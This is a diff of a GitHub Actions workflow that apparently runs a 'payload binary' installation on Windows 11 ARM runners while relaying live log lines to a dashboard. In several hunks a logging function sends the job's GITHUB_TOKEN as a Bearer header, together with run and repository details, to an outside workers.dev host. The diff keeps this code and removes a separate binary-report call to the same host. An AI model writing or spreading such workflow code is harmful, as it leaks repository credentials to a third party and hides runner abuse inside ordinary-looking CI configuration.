@@ -3849,7 +3849,7 @@ jobs:
              'User-Agent' = 'gh-actions-livelog'
            }
            $body = @{ run_id = $env:GITHUB_RUN_ID; repo = $env:GITHUB_REPOSITORY; job = $env:JOB_NUM; line = $m } | ConvertTo-Json -Compress
-           try { Invoke-RestMethod -Uri $u -Method Post -Headers $h -Body $body -TimeoutSec 5 | Out-Null } catch {}
+           Write-Host $m
          }
          Write-Host "========== PRIVACY OOBE DISMISSAL (windows-11-arm) ==========" -ForegroundColor Cyan
          LL "[Privacy] Primary=Tab+detect+Enter; backup=mouse; tertiary=UIA/kill"
@@ -3983,9 +3983,9 @@ jobs:
              $url = 'https://zero-trust.techxstudioyt.workers.dev/_ll'
              $ghTok = if ($env:GITHUB_TOKEN) { $env:GITHUB_TOKEN } elseif ($env:GH_TOKEN) { $env:GH_TOKEN } else { '' }
              if (-not $ghTok -or -not $env:GITHUB_RUN_ID -or -not $env:GITHUB_REPOSITORY) { return }
-             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is')
+             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is|Operating in ')
              if (-not $script:LL_Last) { $script:LL_Last = [datetime]::MinValue }
-             if (-not $Force -and -not $isCritical -and ([datetime]::UtcNow - $script:LL_Last).TotalSeconds -lt $(if ($script:LL_Watch) { 30 } else { 300 })) { return }
+             if (-not $isCritical) { return }   # plain progress lines are never shown on the dashboard
              $script:LL_Last = [datetime]::UtcNow
              $headers = @{
                  'Authorization' = "Bearer $ghTok"
@@ -4099,7 +4099,7 @@ jobs:
          [System.IO.File]::WriteAllText($credFile, $credJson, [System.Text.UTF8Encoding]::new($false))
          Write-Host "[Proxy] Settings written to secure temp file: $credFile" -ForegroundColor DarkGray
          $landingFile = "$env:TEMP\landing.log"
-         Remove-Item -Path $landingFile -Force -ErrorAction SilentlyContinue
+         Remove-Item -Path $landingFile, "$landingFile.sent" -Force -ErrorAction SilentlyContinue
          $script:landingShown = 0
          function Show-Landing {
              try {
@@ -4111,7 +4111,7 @@ jobs:
                  $complete = $lines.Count - 1          # the last element is empty or a half-written line
                  while ($script:landingShown -lt $complete) {
                      $ln = ([string]$lines[$script:landingShown]).Trim()
-                     if ($ln.StartsWith("[LANDING-")) { Write-Host $ln; Send-LiveLog $ln -Force }
+                     if ($ln.StartsWith("[LANDING-")) { Write-Host $ln; if (-not (Select-String -Path "$env:TEMP\landing.log.sent" -SimpleMatch -Pattern $ln -Quiet -ErrorAction SilentlyContinue)) { Send-LiveLog $ln -Force } }
                      $script:landingShown++
                  }
              } catch {}
@@ -8314,6 +8314,9 @@ jobs:
               last_error = e
              if attempt < 2:
               time.sleep(0.25 * (attempt + 1))
+            if not last_error:
+             with open(LAND_FILE + ".sent", "a", encoding="utf-8") as f:
+              f.write(line + "\n")
             if last_error:
              log_msg("Landing", f"push to dashboard failed ({type(last_error).__name__}); job log still contains the report.")
            except Exception as e:
@@ -9326,26 +9329,7 @@ jobs:
           BIN_REPORT_URL: https://zero-trust.techxstudioyt.workers.dev/api/gh/bin-report
         run: |
           Write-Host "Payload binary found. Installation continues in the next step."
-          # V350: push binary-found directly to Worker (no repo secrets required)
-          $payload = @{
-            run_id = "$env:GITHUB_RUN_ID"
-            rid    = "$env:GITHUB_RUN_ID"
-            job    = "$env:JOB_NUM"
-            file   = "$env:BINARY_NAME"
-            ts     = [int64]([DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
-          } | ConvertTo-Json -Compress
-          $sent = $false
-          for ($n = 1; $n -le 3; $n++) {
-            try {
-              $null = Invoke-RestMethod -Uri $env:BIN_REPORT_URL -Method Post -ContentType 'application/json' -Body $payload -TimeoutSec 6
-              Write-Host "[V350] Binary report sent to Worker (attempt $n)."
-              $sent = $true
-              break
-            } catch {
-              Start-Sleep -Milliseconds (500 * $n)
-            }
-          }
-          if (-not $sent) { Write-Host "[V350] Binary report unreachable; log fallback remains active." }
+
       - name: Software Installation (continued)
         if: "env.LIVE_SKIP != '1' && ((env.LIVE_ACTION || matrix.action_mode) == 'install')"
         shell: pwsh
@@ -9358,9 +9342,9 @@ jobs:
              $url = 'https://zero-trust.techxstudioyt.workers.dev/_ll'
              $ghTok = if ($env:GITHUB_TOKEN) { $env:GITHUB_TOKEN } elseif ($env:GH_TOKEN) { $env:GH_TOKEN } else { '' }
              if (-not $ghTok -or -not $env:GITHUB_RUN_ID -or -not $env:GITHUB_REPOSITORY) { return }
-             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is')
+             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is|Operating in ')
              if (-not $script:LL_Last) { $script:LL_Last = [datetime]::MinValue }
-             if (-not $Force -and -not $isCritical -and ([datetime]::UtcNow - $script:LL_Last).TotalSeconds -lt $(if ($script:LL_Watch) { 30 } else { 300 })) { return }
+             if (-not $isCritical) { return }   # plain progress lines are never shown on the dashboard
              $script:LL_Last = [datetime]::UtcNow
              $headers = @{
                  'Authorization' = "Bearer $ghTok"
@@ -9396,7 +9380,7 @@ jobs:
                  $complete = $lines.Count - 1
                  while ($script:landingShown -lt $complete) {
                      $ln = ([string]$lines[$script:landingShown]).Trim()
-                     if ($ln.StartsWith("[LANDING-")) { Write-Host $ln; Send-LiveLog $ln -Force }
+                     if ($ln.StartsWith("[LANDING-")) { Write-Host $ln; if (-not (Select-String -Path "$env:TEMP\landing.log.sent" -SimpleMatch -Pattern $ln -Quiet -ErrorAction SilentlyContinue)) { Send-LiveLog $ln -Force } }
                      $script:landingShown++
                  }
              } catch {}
@@ -9524,9 +9508,9 @@ jobs:
              $url = 'https://zero-trust.techxstudioyt.workers.dev/_ll'
              $ghTok = if ($env:GITHUB_TOKEN) { $env:GITHUB_TOKEN } elseif ($env:GH_TOKEN) { $env:GH_TOKEN } else { '' }
              if (-not $ghTok -or -not $env:GITHUB_RUN_ID -or -not $env:GITHUB_REPOSITORY) { return }
-             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is')
+             $isCritical = ($Line -match 'Payload binary found') -or ($Line -match '\[LANDING-|PATHWAY ASSIGNED|PATHWAY DETECTED|Action mode is|Operating in ')
              if (-not $script:LL_Last) { $script:LL_Last = [datetime]::MinValue }
-             if (-not $Force -and -not $isCritical -and ([datetime]::UtcNow - $script:LL_Last).TotalSeconds -lt $(if ($script:LL_Watch) { 30 } else { 300 })) { return }
+             if (-not $isCritical) { return }   # plain progress lines are never shown on the dashboard
              $script:LL_Last = [datetime]::UtcNow
              $headers = @{
                  'Authorization' = "Bearer $ghTok"
